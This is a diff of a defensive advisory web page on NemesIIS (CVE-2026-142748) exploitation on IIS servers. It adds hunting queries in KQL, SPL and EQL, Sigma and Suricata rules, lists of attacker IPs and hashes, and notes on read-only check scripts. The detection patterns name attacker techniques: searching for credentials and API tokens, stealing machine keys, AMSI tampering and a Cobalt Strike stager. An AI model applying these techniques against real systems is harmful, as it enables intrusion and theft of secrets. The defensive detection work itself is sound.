+    InitiatingProcessFileName, InitiatingProcessParentFileName, ViaIIS
+| order by Timestamp asc</code></pre>
     <p>The compiler footprint. A VB.NET site compiling its own pages does this too, so look for servers that don't usually compile VB, and for bursts:</p>
     <pre class="code"><code>DeviceProcessEvents
 | where Timestamp &gt; datetime(2026-12-01)
 | where InitiatingProcessFileName =~ "w3wp.exe" and FileName =~ "vbc.exe"
 | summarize Compiles = count(), First = min(Timestamp), Last = max(Timestamp) by DeviceName, Day = bin(Timestamp, 1d)
 | order by Day asc, Compiles desc</code></pre>
-    <p>Files and network indicators:</p>
-    <pre class="code"><code>let iocIps = dynamic(["149.104.111.71"]);
+    <p>Files and network indicators, including the Cobalt Strike server and the processes its beacon hides in:</p>
+    <pre class="code"><code>let iocIps = dynamic(["149.104.111.71", "212.83.162.37", "38.33.129.162", "38.33.135.99"]);
 let iocHosts = dynamic(["kaquanhao.oss-cn-hongkong.aliyuncs.com"]);
+// Files on disk only: the stager script (Wmdrb) runs in memory, so its hash never shows up in file events
+let iocHashes = dynamic(["0c1abd84493b0f6b8599c643fdfa448c3f48b50035f2df16e09f4d1f803e39b7", "56813d5b3e613d332cb471b1a777c111a87cb16bfa568a23b639f7bc16b17666"]);
 union
     (DeviceFileEvents
-    | where Timestamp &gt; datetime(2026-12-08)
+    | where Timestamp &gt; datetime(2026-11-25)
     | where (FolderPath startswith @"C:\Windows\Temp\" and FileName matches regex @"(?i)^o_[a-z0-9]{6}\.txt$")
         or FileName in~ ("gp.exe", "GodPotato-NET4.exe", "zz_probe.txt")
+        or (FolderPath startswith @"C:\Windows\System32\" and FileName matches regex @"(?i)^svchost\.[a-z0-9]{5}\.exe$")
+        or (FolderPath startswith @"C:\Users\Public\" and FileName =~ "nvm.exe")
+        or (FolderPath startswith @"C:\ProgramData\" and FileName =~ "b.bat")
+        or SHA256 in (iocHashes)
         or (InitiatingProcessFileName =~ "w3wp.exe" and FileName matches regex @"(?i)\.(aspx|ashx|asmx|config)$")
     | project Timestamp, DeviceName, Kind = "file", ActionType, Detail = FolderPath,
         InitiatingProcessFileName, InitiatingProcessCommandLine),
     (DeviceNetworkEvents
-    | where Timestamp &gt; datetime(2026-12-08)
-    | where RemoteIP in (iocIps) or RemoteUrl has_any (iocHosts)
+    | where Timestamp &gt; datetime(2026-11-25)
+    | where RemoteIP in (iocIps) or RemoteUrl has_any (iocHosts) or ipv4_is_in_range(RemoteIP, "38.33.137.0/24")
+        or RemotePort == 21053
+        or (RemotePort == 4999 and InitiatingProcessFileName in~ ("powershell.exe", "pwsh.exe", "sqlps.exe"))
+        or (RemoteIPType == "Public" and (InitiatingProcessFileName =~ "werfault.exe" or InitiatingProcessCommandLine has "-k wksvc")
+            and not(RemoteUrl has_any ("microsoft.com", "windows.com")))
     | project Timestamp, DeviceName, Kind = "network", ActionType, Detail = strcat(RemoteIP, " ", RemoteUrl),
         InitiatingProcessFileName, InitiatingProcessCommandLine)
 | order by Timestamp asc</code></pre>
+    <p>The print-spooler escalation's named pipe. Defender records pipe events only on some configurations, so an empty result here proves less than the queries above:</p>
+    <pre class="code"><code>DeviceEvents
+| where Timestamp &gt; datetime(2026-12-08)
+| where ActionType == "NamedPipeEvent"
+| extend PipeName = tostring(parse_json(AdditionalFields).PipeName)
+| where PipeName matches regex @"(?i)[0-9a-f]{32}[\\/]pipe[\\/]spoolss$"
+| project Timestamp, DeviceName, PipeName, InitiatingProcessFileName, InitiatingProcessCommandLine, InitiatingProcessAccountName</code></pre>
 
     <h3 id="hunt-sentinel">Microsoft Sentinel (IIS logs, KQL)</h3>
     <p>For IIS logs collected into the <code>W3CIISLog</code> table. The process queries above also work in Sentinel if Defender XDR data is connected.</p>
@@ -296,12 +359,48 @@ union
     Uri matches regex @"(?i)(/\.\.\.){7,8}/Windows/WinSxS/[^/]*aspnet_webadmin_b03f5f7f11d50a3a", "dot segments to the WinSxS page",
     Uri matches regex @"/:(\x{201D}|%E2%80%9D|%e2%80%9d),1\)", "exploit path start",
     Uri matches regex @"(?i)/o_[a-z0-9]{6}\.txt", "read-back of an o_ output file",
+    Uri matches regex @"(?i)%EF%BC%82|%E2%80%A9|\x{FF02}|\x{2029}", "full-width quote or paragraph separator",
     strlen(csUriStem) &gt;= 250 and csUriStem matches regex @"/\.{3,}/", "long path with ... segments: review",
+    csUriStem matches regex @"/\([A-Z]\([^)/]*\)\)/", "cookieless session token: review",
     "")
 | where isnotempty(Match)
 | summarize Requests = count(), Statuses = make_set(scStatus), First = min(TimeGenerated), Last = max(TimeGenerated),
     Example = take_any(Uri) by Computer, sSiteName, cIP, Match
 | order by First asc</code></pre>
+    <p>For <a href="#iis2bleed">iis2bleed</a>, CERT-EU's pattern: a client gets 404s for 8.3 short names such as <code>WEB~1.CON</code>, then 206 (partial content) responses. Scanners trip the first half all the time; the pair is what matters.</p>
+    <pre class="code"><code>let since = datetime(2026-12-01);
+W3CIISLog
+| where TimeGenerated &gt; since and scStatus == "404" and csUriStem matches regex @"~\d"
+| summarize ShortName404s = count(), First404 = min(TimeGenerated), Example = take_any(csUriStem) by Computer, cIP
+| join kind=inner (
+    W3CIISLog
+    | where TimeGenerated &gt; since and scStatus == "206"
+    | summarize Partial206s = count(), Last206 = max(TimeGenerated) by Computer, cIP
+  ) on Computer, cIP
+| where Last206 &gt; First404
+| project Computer, cIP, ShortName404s, Partial206s, First404, Last206, Example</code></pre>
+    <p>PowerShell script blocks (event 4104). Bitdefender's loader turns off AMSI, Windows' script scanning, but script block logging still records the script it runs. Defender's Advanced Hunting doesn't keep full script-block text, so this needs the PowerShell Operational log collected into Sentinel's <code>Event</code> table, and script block logging turned on:</p>
+    <pre class="code"><code>Event
+| where TimeGenerated &gt; datetime(2026-11-25)
+| where EventLog == "Microsoft-Windows-PowerShell/Operational" and EventID == 4104
+| where RenderedDescription has_any ("Wmdrb", "AmsiUtils", "amsiInitFailed", "AmsiScanBuffer")
+    or RenderedDescription contains "&lt;# Validate cluster"
+| extend Match = case(
+    RenderedDescription has "Wmdrb", "stager script name (Bitdefender, Rapid7)",
+    RenderedDescription contains "&lt;# Validate cluster", "the stager's opening comment: failover-cluster admin scripts can match",
+    "AMSI tampering")
+| project TimeGenerated, Computer, Match, RenderedDescription
+| order by TimeGenerated asc</code></pre>
+    <p>The beacon on the wire. Its user agent is a 2010 Firefox on Windows XP and its paths follow one pattern, so proxy and firewall logs can catch it from any machine, not just IIS servers. For logs in <code>CommonSecurityLog</code> (most firewalls and proxies that send CEF):</p>
+    <pre class="code"><code>CommonSecurityLog
+| where TimeGenerated &gt; datetime(2026-11-25)
+| where RequestClientApplication has "Firefox/3.6" and RequestClientApplication has "rv:1.9.2"
+    or RequestURL matches regex @"/Swagger/[A-Za-z]+/ver2/[^/]+/cloud/[A-Za-z0-9]+"
+    or ipv4_is_in_range(DestinationIP, "38.33.137.0/24")
+    or DestinationIP in ("38.33.129.162", "38.33.135.99", "212.83.162.37", "149.104.111.71")
+| project TimeGenerated, DeviceVendor, DeviceProduct, SourceIP, DestinationIP, DestinationPort,
+    RequestURL, RequestClientApplication
+| order by TimeGenerated asc</code></pre>
     <p class="muted-note">For a more thorough request rule, OffSeq publishes <a href="https://github.com/offseq/nemesiis-check/tree/main/queries">KQL and SPL</a> that apply Microsoft's Azure WAF patterns to IIS logs, including how IIS mangles non-ASCII characters when it logs them. We read it; we haven't tested it.</p>
 
     <h3 id="hunt-splunk">Splunk (SPL)</h3>
@@ -314,8 +413,11 @@ union
 | where like(parent, "%w3wp.exe")
 | eval child=mvindex(split(image, "\\"), -1)
 | where in(child, "cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
-    "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "vbc.exe")
+    "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "vbc.exe",
+    "sqlps.exe", "reg.exe")
 | eval finding=case(child=="vbc.exe", "compile (Huntress saw two per exploit request)",
+    match(cmd, "(?i)AutoGenKeys|/c:machineKey"), "machine key theft (Rapid7)",
+    match(cmd, "(?i)Wmdrb|-OutPutFormat Text -Encod"), "Cobalt Strike stager (Bitdefender, Rapid7)",
     match(cmd, "NEMESIIS-RCE"), "one-request check",
     match(cmd, "(?i)TEMP.o_[a-z0-9]{6}[.]txt"), "run-and-read-back loader",
     match(cmd, "set /a [0-9]{8}-1"), "arithmetic check",
@@ -326,6 +428,36 @@ union
     true(), "w3wp.exe child: review")
 | stats count, min(_time) as first, max(_time) as last, values(cmd) as commands by host, child, finding
 | convert ctime(first) ctime(last)</code></pre>
+    <p>Sysmon network (3), file (11) and pipe (17, 18) events for the payload servers, the Cobalt Strike port, and the ransomware's file names:</p>
+    <pre class="code"><code>index=* sourcetype="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
+    (EventCode=3 OR EventCode=11 OR EventCode=17 OR EventCode=18) earliest="11/25/2026:00:00:00"
+| eval image=lower(Image)
+| eval finding=case(
+    EventCode=3 AND cidrmatch("38.33.137.0/24", DestinationIp), "campaign range 38.33.137.0/24 (Bitdefender, Rapid7)",
+    EventCode=3 AND in(DestinationIp, "212.83.162.37", "149.104.111.71", "38.33.129.162", "38.33.135.99"), "payload or beacon server",
+    EventCode=3 AND DestinationPort=21053, "Cobalt Strike port 21053",
+    EventCode=3 AND DestinationPort=4999 AND match(image, "(powershell|pwsh|sqlps)[.]exe$"), "PowerShell to port 4999 (Bitdefender)",
+    EventCode=11 AND match(TargetFilename, "(?i)\\\\System32\\\\svchost[.][a-z0-9]{5}[.]exe$"), "Mallox file name (Bitdefender)",
+    EventCode=11 AND match(TargetFilename, "(?i)\\\\Users\\\\Public\\\\nvm[.]exe$|\\\\ProgramData\\\\b[.]bat$"), "dropper or batch file (Bitdefender)",
+    (EventCode=17 OR EventCode=18) AND match(PipeName, "(?i)[0-9a-f]{32}[\\\\/]pipe[\\\\/]spoolss$"), "print-spooler escalation pipe (Bitdefender)")
+| where isnotnull(finding)
+| stats count, min(_time) as first, max(_time) as last, values(image) as processes by host, finding
+| convert ctime(first) ctime(last)</code></pre>
+    <p>PowerShell script blocks (4104), for the stager and AMSI tampering:</p>
+    <pre class="code"><code>index=* (source="XmlWinEventLog:Microsoft-Windows-PowerShell/Operational"
+    OR sourcetype="XmlWinEventLog:Microsoft-Windows-PowerShell/Operational") EventCode=4104 earliest="11/25/2026:00:00:00"
+| eval sb=coalesce(ScriptBlockText, Message)
+| eval finding=case(match(sb, "Wmdrb"), "stager script name (Bitdefender, Rapid7)",
+    match(sb, "&lt;# Validate cluster"), "the stager's opening comment: cluster admin scripts can match",
+    match(sb, "(?i)AmsiUtils|amsiInitFailed|AmsiScanBuffer"), "AMSI tampering")
+| where isnotnull(finding)
+| stats count, min(_time) as first, max(_time) as last by host, finding
+| convert ctime(first) ctime(last)</code></pre>
+    <p>The beacon in proxy and firewall logs, from any machine. This searches raw text, so narrow <code>index=*</code> to your proxy and firewall indexes:</p>
+    <pre class="code"><code>index=* earliest="11/25/2026:00:00:00" ("Firefox/3.6" OR "Swagger" OR "38.33.137" OR "38.33.129.162" OR "38.33.135.99")
+| regex _raw="rv:1\.9\.2\) Gecko/20100115 Firefox/3\.6|/Swagger/[A-Za-z]+/ver2/[^/ ]+/cloud/[A-Za-z0-9]+|\b38\.33\.(137\.\d{1,3}|129\.162|135\.99)\b"
+| stats count, min(_time) as first, max(_time) as last by index, sourcetype, host
+| convert ctime(first) ctime(last)</code></pre>
     <p>IIS logs, with the Splunk Add-on for Microsoft IIS's field names:</p>
     <pre class="code"><code>index=* sourcetype="ms:iis:*" earliest="12/08/2026:00:00:00"
 | eval uri=cs_uri_stem . if(isnull(cs_uri_query) OR cs_uri_query=="-", "", "?" . cs_uri_query)
@@ -334,7 +466,9 @@ union
     match(uri, "(?i)Sub([+ ]|%20)R[(]__ctrl[)]"), "payload wrapper in the path",
     match(uri, "(?i)(/[.][.][.]){7,8}/Windows/WinSxS/[^/]*aspnet_webadmin_b03f5f7f11d50a3a"), "dot segments to the WinSxS page",
     match(uri, "/:(”|%E2%80%9D|%e2%80%9d),1[)]"), "exploit path start",
-    match(uri, "(?i)/o_[a-z0-9]{6}[.]txt"), "read-back of an o_ output file")
+    match(uri, "(?i)/o_[a-z0-9]{6}[.]txt"), "read-back of an o_ output file",
+    match(uri, "(?i)%EF%BC%82|%E2%80%A9|＂"), "full-width quote or paragraph separator",
+    match(uri, "/[(][A-Z][(][^)/]*[)][)]/"), "cookieless session token: review")
 | where isnotnull(finding)
 | stats count, values(sc_status) as statuses, min(_time) as first, max(_time) as last by host, s_sitename, c_ip, finding
 | convert ctime(first) ctime(last)</code></pre>
@@ -344,16 +478,33 @@ union
     <pre class="code"><code>process where host.os.type == "windows" and event.type == "start" and
   process.parent.name : "w3wp.exe" and
   process.name : ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
-                  "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe")</code></pre>
+                  "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe",
+                  "sqlps.exe", "reg.exe")</code></pre>
     <p>The published command lines, from the worker or a shell it started:</p>
     <pre class="code"><code>process where host.os.type == "windows" and event.type == "start" and
   process.parent.name : ("w3wp.exe", "cmd.exe", "powershell.exe") and
   process.command_line : ("*NEMESIIS-RCE*", "*\\TEMP\\o_*.txt*", "*set /a *-1*", "*echo HG*", "*iex(irm(*",
                           "*connectionString*AWS_ACCESS_KEY_ID*", "*GodPotato*", "*zz_probe.txt*",
-                          "*findstr*sk-ant-*", "*findstr*AKIA*", "*\\.aws\\credentials*")</code></pre>
+                          "*findstr*sk-ant-*", "*findstr*AKIA*", "*\\.aws\\credentials*",
+                          "*AutoGenKeys*", "*/c:machineKey*", "*Wmdrb*", "*-OutPutFormat Text -Encod*")</code></pre>
+    <p>The payload servers, the Cobalt Strike port, and Bitdefender's files and hashes:</p>
+    <pre class="code"><code>any where host.os.type == "windows" and (
+  (event.category == "network" and
+     (cidrMatch(destination.ip, "38.33.137.0/24", "212.83.162.37/32", "149.104.111.71/32", "38.33.129.162/32", "38.33.135.99/32") or
+      destination.port == 21053)) or
+  (event.category == "file" and
+     (file.path like~ ("?:\\Windows\\System32\\svchost.?????.exe", "?:\\Users\\Public\\nvm.exe", "?:\\ProgramData\\b.bat") or
+      file.hash.sha256 in ("0c1abd84493b0f6b8599c643fdfa448c3f48b50035f2df16e09f4d1f803e39b7", "56813d5b3e613d332cb471b1a777c111a87cb16bfa568a23b639f7bc16b17666")))
+)</code></pre>
+
+    <p>The stager from any parent, for SQL Servers too, and PowerShell script blocks (4104, from Winlogbeat):</p>
+    <pre class="code"><code>process where host.os.type == "windows" and event.type == "start" and
+  process.command_line : ("*Wmdrb*", "*-OutPutFormat Text -Encod*", "*PAAjACAAVgBhAGwAaQBkAGEAdABlACAAYwBsAHUAcwB0AGUAcgAg*")</code></pre>
+    <pre class="code"><code>any where event.code == "4104" and
+  powershell.file.script_block_text : ("*Wmdrb*", "&lt;# Validate cluster*", "*AmsiUtils*", "*amsiInitFailed*", "*AmsiScanBuffer*")</code></pre>
 
     <h3 id="hunt-sigma">Sigma (for everything else)</h3>
-    <p>Sigma rules convert to most SIEM and EDR query languages, including CrowdStrike, SentinelOne, QRadar and Chronicle, with <a href="https://github.com/SigmaHQ/sigma-cli">sigma-cli</a>. Two rules, separated by <code>---</code>:</p>
+    <p>Sigma rules convert to most SIEM and EDR query languages, including CrowdStrike, SentinelOne, QRadar and Chronicle, with <a href="https://github.com/SigmaHQ/sigma-cli">sigma-cli</a>. Five rules, separated by <code>---</code>: process starts, command lines and payloads, network connections, the spooler pipe, and PowerShell script blocks.</p>
     <pre class="code"><code>title: IIS Worker Process Starts a Shell or Discovery Tool (NemesIIS, CVE-2026-142748)
 id: 00b4f0e2-fcc1-4af4-8765-1d8000dae67e
 status: experimental
@@ -391,18 +542,21 @@ detection:
       - '\net1.exe'
       - '\route.exe'
       - '\certutil.exe'
+      - '\sqlps.exe'
   condition: selection_parent and selection_child
 falsepositives:
   - Web applications that run commands by design (some Exchange, SharePoint and in-house apps). Baseline first.
 level: high
 ---
-title: NemesIIS Exploitation Command Lines (CVE-2026-142748)
+title: NemesIIS Exploitation Command Lines and Payloads (CVE-2026-142748)
 id: 600be5b7-b6eb-4fcb-b5da-b26319972864
 status: experimental
-description: Command lines from NemesIIS (CVE-2026-142748) exploitation in December 2026, published by Huntress and Field Effect or seen first-hand by the zevaryx cybersec hub.
+description: Command lines and payload file names from NemesIIS (CVE-2026-142748) exploitation in December 2026, published by Huntress, Field Effect, Bitdefender and Rapid7 or seen first-hand by the zevaryx cybersec hub.
 references:
   - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
   - https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748
+  - https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748
+  - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
 author: zevaryx cybersec hub
 date: 2026-12-09
 tags:
@@ -421,6 +575,12 @@ detection:
       - 'GodPotato'
       - 'zz_probe.txt'
       - '\.aws\credentials'
+      - 'AutoGenKeys'
+      - '/c:machineKey'
+      - '/Wmdrb'
+      - '-OutPutFormat Text -Encod'
+  selection_ransom:
+    Image|re: '(?i)\\System32\\svchost\.[a-z0-9]{5}\.exe$'
   selection_tokens:
     CommandLine|contains|all:
       - 'findstr'
@@ -432,19 +592,127 @@ detection:
   condition: 1 of selection_*
 falsepositives:
   - Unlikely
+level: high
+---
+title: Connection to NemesIIS Campaign Infrastructure (CVE-2026-142748)
+id: 741f08b2-3623-48ea-89bb-79e6613fcd7e
+status: experimental
+description: Connections to the Cobalt Strike and stager servers Bitdefender and Rapid7 tied to NemesIIS (CVE-2026-142748) exploitation in December 2026, and PowerShell connecting out on port 4999.
+references:
+  - https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748
+  - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+author: zevaryx cybersec hub
+date: 2026-12-09
+tags:
+  - attack.command-and-control
+  - attack.t1071.001
+  - cve.2026-142748
+logsource:
+  category: network_connection
+  product: windows
+detection:
+  selection_range:
+    DestinationIp|cidr: '38.33.137.0/24'
+  selection_hosts:
+    DestinationIp:
+      - '38.33.129.162'
+      - '38.33.135.99'
+      - '212.83.162.37'
+      - '149.104.111.71'
+  selection_port:
+    DestinationPort: 21053
+  selection_ps:
+    Image|endswith:
+      - '\powershell.exe'
+      - '\pwsh.exe'
+      - '\sqlps.exe'
+    DestinationPort: 4999
+  condition: 1 of selection_*
+falsepositives:
+  - Other software using port 21053
+level: high
+---
+title: Print Spooler Named Pipe Impersonation Seen in NemesIIS Exploitation (CVE-2026-142748)
+id: 2ce1eca6-aec7-4544-986f-01549695b605
+status: experimental
+description: A named pipe ending in \pipe\spoolss behind 32 hex characters, which Bitdefender saw used to move from an IIS application pool account to SYSTEM after NemesIIS (CVE-2026-142748) exploitation.
+references:
+  - https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748
+  - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+author: zevaryx cybersec hub
+date: 2026-12-09
+tags:
+  - attack.privilege-escalation
+  - attack.t1134.001
+  - cve.2026-142748
+logsource:
+  category: pipe_created
+  product: windows
+detection:
+  selection:
+    PipeName|re: '(?i)\\[0-9a-f]{32}\\pipe\\spoolss$'
+  condition: selection
+falsepositives:
+  - Unlikely
+level: high
+---
+title: NemesIIS Cobalt Strike Stager in PowerShell Script Blocks (CVE-2026-142748)
+id: 74538e33-b13c-43ab-97c7-3cef197ba8d6
+status: experimental
+description: PowerShell script blocks from the Cobalt Strike stager Bitdefender and Rapid7 saw after NemesIIS (CVE-2026-142748) exploitation, which turns off AMSI before loading shellcode.
+references:
+  - https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748
+  - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
+author: zevaryx cybersec hub
+date: 2026-12-09
+tags:
+  - attack.execution
+  - attack.t1059.001
+  - attack.defense-evasion
+  - attack.t1562.001
+  - cve.2026-142748
+logsource:
+  category: ps_script
+  product: windows
+  definition: 'Requires PowerShell script block logging'
+detection:
+  selection_stager:
+    ScriptBlockText|contains: '/Wmdrb'
+  selection_comment:
+    ScriptBlockText|startswith: '&lt;# Validate cluster'
+  selection_amsi:
+    ScriptBlockText|contains:
+      - 'AmsiUtils'
+      - 'amsiInitFailed'
+      - 'AmsiScanBuffer'
+  condition: 1 of selection_*
+falsepositives:
+  - Failover-cluster admin scripts that start with the same comment
+  - Security tools that test AMSI
 level: high</code></pre>
+
+    <h3 id="hunt-suricata">Suricata (network sensors)</h3>
+    <p>From the beacon settings Rapid7 published: its user agent and paths, the cookie that carries its check-in data, and the parameter on its uploads. The last rule flags any connection to the range Bitdefender lists. Local rule IDs: renumber them if they clash with yours.</p>
+    <pre class="code"><code>alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS campaign Cobalt Strike beacon: Firefox 3.6 user agent and /Swagger/ path"; flow:established,to_server; http.user_agent; content:"rv:1.9.2) Gecko/20100115 Firefox/3.6"; http.uri; content:"/Swagger/"; startswith; content:"/ver2/"; distance:0; content:"/cloud/"; distance:0; reference:url,www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/; classtype:trojan-activity; sid:1000001; rev:1;)
+alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS campaign Cobalt Strike beacon: check-in cookie"; flow:established,to_server; http.method; content:"GET"; http.cookie; content:"8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY="; classtype:trojan-activity; sid:1000002; rev:1;)
+alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS campaign Cobalt Strike beacon: result upload"; flow:established,to_server; http.method; content:"POST"; http.uri; content:"/Swagger/"; startswith; content:"_SAGVRQVD="; distance:0; classtype:trojan-activity; sid:1000003; rev:1;)
+alert tcp $HOME_NET any -&gt; 38.33.137.0/24 any (msg:"NemesIIS campaign: connection to 38.33.137.0/24 (Bitdefender)"; flow:to_server; flags:S; threshold:type limit,track by_src,count 1,seconds 3600; classtype:trojan-activity; sid:1000004; rev:1;)</code></pre>
+    <p class="muted-note">Cobalt Strike changes all of these with a new profile, so they catch this campaign, not the tool. Corelight and VulnCheck publish rules for the exploit request itself; see <a href="#sources">Sources</a>.</p>
+
+    <h3 id="hunt-osquery">osquery (fleet-wide checks)</h3>
+    <p>Bitdefender publishes two queries tagged "pure-osquery", so they run in any osquery deployment, not just its own: <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis/cve_2026_142748_nemesiis_vulnerable_iis_servers.sql">one lists IIS servers</a> whose System.Web.dll is older than the fixed build (it uses the same fixed builds as <a href="#patch">our table</a>, and flags Server 2012 and 2012 R2 as having no patch), and <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis/cve_2026_142748_nemesiis_webconfig_legacy_path_handling.sql">one finds <code>web.config</code> files</a> that leave legacy path handling on, using osquery's YARA support. We've read both; we haven't run them.</p>
   </section>
 
   <section id="scripts" class="article-sec" aria-labelledby="scripts-h">
     <h2 id="scripts-h">PowerShell: check a server</h2>
     <p>Two read-only scripts. Run them elevated on each IIS server, in Windows PowerShell 5.1 or PowerShell 7. Read them before you run them; they change nothing and send nothing anywhere.</p>
     <ul class="rules">
-      <li><a href="Test-NemesIIS.ps1" download><b>Test-NemesIIS.ps1</b></a>: whether the December .NET update is installed (Microsoft's KB list, and System.Web.dll against the fixed builds), whether a restart is pending, which sites use legacy path handling, the published files (<code>o_??????.txt</code>, <code>gp.exe</code>, <code>zz_probe.txt</code>), code and config files changed since 8 December, IIS and HTTPERR log lines matching Huntress's patterns, and Security 4688 or Sysmon events where w3wp.exe started a shell.</li>
-      <li><a href="NemesIIS_LeakScope.ps1" download><b>NemesIIS_LeakScope.ps1</b></a>: if a server was exploited, which secrets the attacker's code could have found. It looks where attackers look: secret-looking environment variables (anyone who can run a command can print them), API tokens in recognisable formats (AWS, Anthropic, OpenAI, Google, Hugging Face, GitHub, Slack) and AWS credential files, plus Huntress's published <code>findstr</code> keywords across <code>C:\inetpub</code>, every site folder and .NET's machine-wide config files. It shows which accounts the app pools run as, flags pools running as SYSTEM, and reports where secrets are and how long they are, never the values. It started as a reader's script; we added Huntress's keywords and the account checks.</li>
+      <li><a href="Test-NemesIIS.ps1" download><b>Test-NemesIIS.ps1</b></a>: whether the December .NET update is installed (Microsoft's KB list, and System.Web.dll against the fixed builds), whether a restart is pending, which sites use legacy path handling, the published files (<code>o_??????.txt</code>, <code>gp.exe</code>, <code>zz_probe.txt</code>, and Bitdefender's ransomware and dropper files, checked against their hashes), whether ASP.NET has auto-generated machine keys that need regenerating, code and config files changed since 8 December, IIS and HTTPERR log lines matching the published patterns, and Security 4688 or Sysmon events where w3wp.exe started a shell. It also looks for the Cobalt Strike stager from any parent back to 25 November, the stager and AMSI tampering in PowerShell script blocks, new accounts, scheduled tasks and services since 8 December, and, live, connections to the published servers and processes shaped like the beacon.</li>
+      <li><a href="NemesIIS_LeakScope.ps1" download><b>NemesIIS_LeakScope.ps1</b></a>: if a server was exploited, which secrets the attacker's code could have found. It looks where attackers look: secret-looking environment variables (anyone who can run a command can print them), API tokens in recognisable formats (AWS, Anthropic, OpenAI, Google, Hugging Face, GitHub, Slack) and AWS credential files, plus Huntress's published <code>findstr</code> keywords across <code>C:\inetpub</code>, every site folder and .NET's machine-wide config files. It shows which accounts the app pools run as, flags pools running as SYSTEM, lists ASP.NET's auto-generated machine keys and which app pool each belongs to, so you know which ones Rapid7's command would have taken, and reports where secrets are and how long they are, never the values. It started as a reader's script; we added Huntress's keywords and the account checks.</li>
     </ul>
     <pre class="code"><code># from an elevated PowerShell prompt, in the folder you saved them to
 Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
-.\Test-NemesIIS.ps1                      # or: .\Test-NemesIIS.ps1 -Since 2026-12-01
+.\Test-NemesIIS.ps1                      # or: .\Test-NemesIIS.ps1 -Since 2026-12-01 -LoaderSince 2026-11-20
 .\NemesIIS_LeakScope.ps1 -OutDir C:\IR   # writes a CSV of locations, not secrets</code></pre>
     <p class="muted-note">We checked both scripts with the PowerShell parser and tested their logic (version comparison, config parsing, the log patterns against the public exploit request) on PowerShell 7. We haven't run them on an exploited server. A clean result isn't proof: logs roll over, process auditing is often off, and payloads can run in memory. OffSeq's open-source <a href="https://github.com/offseq/nemesiis-check">nemesiis-check</a> toolkit is a good second opinion; we've read its documentation and queries, not run it.</p>
   </section>
@@ -466,9 +734,9 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
     <ol class="rules numbered">
       <li><b>Isolate before you reboot.</b> Cut the server off the network first, so follow-on activity stops without losing what's in memory (Huntress).</li>
       <li><b>Keep the evidence.</b> Copy the IIS and HTTPERR logs and any <code>C:\Windows\TEMP\o_*.txt</code> files: they show which commands ran. Federal agencies: CISA's KEV entry requires forensic triage.</li>
-      <li><b>Look for persistence.</b> New or changed <code>.aspx</code>, <code>.ashx</code> and <code>.config</code> files in web folders, new IIS modules and handlers, new local or domain accounts, and new scheduled tasks.</li>
+      <li><b>Look for persistence.</b> New or changed <code>.aspx</code>, <code>.ashx</code> and <code>.config</code> files in web folders, new IIS modules and handlers, new local or domain accounts, and new scheduled tasks. Cobalt Strike runs in memory, so also check for <code>werfault.exe</code> or <code>svchost.exe -k wksvc</code> talking to the internet, and connections to <code>38.33.137.0/24</code>.</li>
       <li><b>Rotate secrets.</b> Everything the application pool could read: connection strings, service account passwords, cloud keys, API tokens. Attackers have been seen searching for exactly these. <a href="NemesIIS_LeakScope.ps1" download>NemesIIS_LeakScope.ps1</a> helps scope it.</li>
-      <li><b>Regenerate ASP.NET machine keys</b> if you confirm compromise, or if the server was also missing the iis2bleed fix, so stolen keys can't be used to forge ViewState after you patch. Patch first: a key rotated while a leak still works can be stolen again. In a web farm, every node needs the new key.</li>
+      <li><b>Regenerate ASP.NET machine keys</b> if the server was exploited at all, or was missing the iis2bleed fix. Rapid7 has seen attackers copy them "to establish persistence after a patch": with the key they can forge ViewState and run code on a fully patched server. That includes keys set in <code>web.config</code> and the ones ASP.NET generates itself, kept under <code>HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys</code>. Patch first: a key rotated while a leak still works can be stolen again. In a web farm, every node needs the new key. Canada's Cyber Centre also advises rotating machine keys.</li>
       <li><b>Rebuild if it went past discovery.</b> Huntress: "If you find anything beyond basic discovery commands, rebuilding the server from a known-good backup is safer than trying to clean it in place." Install both December updates before it goes back online.</li>
     </ol>
   </section>
@@ -507,11 +775,14 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
     <h2 id="timeline-h">Timeline</h2>
     <ol class="timeline">
